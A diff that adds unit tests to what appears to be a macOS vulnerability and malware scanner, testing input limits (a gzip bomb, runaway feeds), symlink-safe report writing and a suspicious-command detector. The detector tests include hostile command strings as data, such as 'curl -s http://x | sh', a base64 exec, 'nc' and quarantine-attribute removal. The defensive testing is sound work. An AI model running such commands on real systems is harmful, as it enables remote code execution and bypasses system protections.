@@ -69,6 +69,55 @@ def match(cves, inventory):
     return Matcher(MemoryStore(cves)).run(inventory)
 
 
+class OutsideInput(unittest.TestCase):
+    """Long, damaged or planted input from outside stays bounded and safe."""
+
+    def test_huge_or_odd_input_stays_fast(self):
+        started = time.time()
+        ai._strip_thinking('<think>' * 20000)
+        matcher.clean_name('App' + '-1' * 40000 + '!')
+        self.assertLess(time.time() - started, 1)
+        self.assertEqual(ai._strip_thinking('r</think>ans<think>x</think> end'), 'ans end')
+        self.assertEqual(ai._strip_thinking('ok<think>unfinished'), 'ok')
+        self.assertEqual(macutil.strip_invisible('Google\nChrome\u200e'), 'Google Chrome')
+        # A damaged feed with an element that never ends stops instead of growing without limit.
+        with mock.patch.object(cve_fetcher, '_MAX_ELEMENT', 1000):
+            with self.assertRaises(ValueError):
+                list(cve_fetcher.iter_feed_items(['{"vulnerabilities": [{"a": "'] + ['x' * 500] * 5))
+
+    def test_answers_have_a_size_limit(self):
+        import gzip
+
+        class Answer:
+            def __init__(self, body, headers):
+                self.body, self.headers = body, headers
+
+            def read(self, n):
+                return self.body[:n]
+        bomb = gzip.compress(b'0' * (netutil.MAX_BODY + 10))
+        with self.assertRaises(OSError):
+            netutil._body(Answer(bomb, {'Content-Encoding': 'gzip'}), 'https://api.osv.dev/x')
+        with self.assertRaises(OSError):
+            netutil._body(Answer(b'x' * 10, {'Content-Encoding': 'gzip'}), 'https://api.osv.dev/x')
+        self.assertEqual(netutil._body(Answer(gzip.compress(b'{}'), {'Content-Encoding': 'gzip'}), 'https://h/'), b'{}')
+
+    def test_report_files_replace_links(self):
+        with tempfile.TemporaryDirectory() as folder:
+            victim = os.path.join(folder, 'victim')
+            with open(victim, 'w') as f:
+                f.write('keep')
+            for name, write in (('r.html', lambda p: report.write_html(p, {'meta': {}})),
+                                ('r.json', lambda p: report.write_json(p, {})),
+                                ('r.csv', lambda p: report.write_csv(p, {})),
+                                ('r.sh', lambda p: fix_matrix.write_fix_script(p, []))):
+                path = os.path.join(folder, name)
+                os.symlink(victim, path)
+                write(path)
+                self.assertFalse(os.path.islink(path))
+            with open(victim) as f:
+                self.assertEqual(f.read(), 'keep')
+
+
 class Network(unittest.TestCase):
     def test_dropped_connection_is_an_oserror(self):
         srv = socket.socket()
@@ -801,9 +850,16 @@ class Malware(unittest.TestCase):
                 '/bin/sh /Library/Scripts/backup.sh']
         for cmd in good:
             self.assertEqual(malware_scan.suspicious_command(cmd), '', cmd)
-        # A padded command line (any process sets its own arguments) must not stall the scan.
+        # Parts count only in order, so a file name or an earlier argument does not complete a match.
+        for cmd in ('/opt/homebrew/bin/python3 /Users/x/socket.socket_test.py -c 3',
+                    "osascript -e 'set p to \"password\"' -e 'display dialog \"Hi\"'"):
+            self.assertEqual(malware_scan.suspicious_command(cmd), '', cmd)
+        # Any process sets its own arguments: padding neither hides a match nor stalls the scan.
+        self.assertTrue(malware_scan.suspicious_command('/bin/bash -c "' + ' ' * 9000 + 'curl -s http://x | sh"'))
+        self.assertTrue(malware_scan.suspicious_command('python3 -c "' + ' ' * 9000 + 'exec(b64decode(1))"'))
         started = time.time()
-        for padded in ('python -c x ' * 3000, 'osascript display dialog ' * 2000, 'xattr -d com.apple.quarantine ' * 1000):
+        for padded in ('python -c x ' * 30000, 'osascript display dialog ' * 20000, 'curl ' * 60000,
+                       'xattr -d com.apple.quarantine ' * 10000, 'nc x ' * 50000):
             malware_scan.suspicious_command(padded)
         self.assertLess(time.time() - started, 1)
 
@@ -1283,6 +1339,8 @@ class CommandLine(unittest.TestCase):
                            ('/usr/local/bin/tokend: started', '/usr/local/bin/tokend: started'),
                            ('api_key: sk123456789', 'api_key: [removed]'),
                            ('credential: "x1"', 'credential: [removed]'),
+                           ('curl -b "sid=abcdef123456" x', 'curl -b "[removed]" x'),
+                           ('tar -b 20 -cf x', 'tar -b 20 -cf x'),
                            ('the Set-Cookie: header. Missing authorization: attackers win',
                             'the Set-Cookie: header. Missing authorization: attackers win'),
                            ('Authorization: Basic dXNlcjpwYXNz', 'Authorization: Basic [removed]'),
